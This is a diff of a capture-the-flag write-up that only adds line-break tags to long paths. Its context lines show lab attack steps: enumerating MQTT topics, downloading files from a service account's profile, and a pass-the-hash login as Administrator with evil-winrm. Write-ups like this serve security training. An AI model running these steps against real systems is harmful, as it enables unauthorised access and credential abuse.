@@ -74,7 +74,7 @@ curl --noproxy '*' -sSI --max-time 15 "http://$TARGET_IP/"
 mosquitto_sub -h "$TARGET_IP" -p 1883 -t 'GhostProtocolZero/#' -v
 ```
 
-The root web page is an IIS landing page containing a looping video; it does not expose the application flow. MQTT is more useful. Its telemetry names the secure file-sharing application and a Gogs service. The retained topic `GhostProtocolZero/systems/node/secureshare/healthcheck` contains a `telemetry.url` field consumed by a Windows health-check worker. The secure application challenges with NTLM.
+The root web page is an IIS landing page containing a looping video; it does not expose the application flow. MQTT is more useful. Its telemetry names the secure file-sharing application and a Gogs service. The retained topic <code>GhostProtocolZero/<wbr>systems/<wbr>node/<wbr>secureshare/<wbr>healthcheck</code> contains a `telemetry.url` field consumed by a Windows health-check worker. The secure application challenges with NTLM.
 
 Map the virtual hosts to the spawned machine's edge IP, then verify the HTTP challenge:
 
@@ -166,7 +166,7 @@ download_file 'users\svc_canary\AppData\Roaming\Microsoft\Windows\Recent\db.zip.
 strings -el evidence/db.zip.lnk | rg -i 'db\.zip|Operations|Management'
 ```
 
-The shortcut pointed to `C:\Users\svc_canary\Documents\Operations\Management\db.zip`. Download and inspect it:
+The shortcut pointed to <code>C:\Users\<wbr>svc_canary\<wbr>Documents\<wbr>Operations\<wbr>Management\<wbr>db.zip</code>. Download and inspect it:
 
 ```bash
 download_file 'users\svc_canary\Documents\Operations\Management\db.zip' evidence/db.zip
@@ -346,7 +346,7 @@ printf 'Administrator NT hash: '; read -rs ADMIN_NT; printf '\n'
 evil-winrm -i "$TARGET_IP" -u Administrator -H "$ADMIN_NT"
 ```
 
-The resulting PowerShell session could read `C:\Users\Administrator\Desktop\root.txt`. The flag is intentionally omitted.
+The resulting PowerShell session could read <code>C:\Users\<wbr>Administrator\<wbr>Desktop\<wbr>root.txt</code>. The flag is intentionally omitted.
 
 Restore the original retained health-check message and normal time synchronization when finished:
 
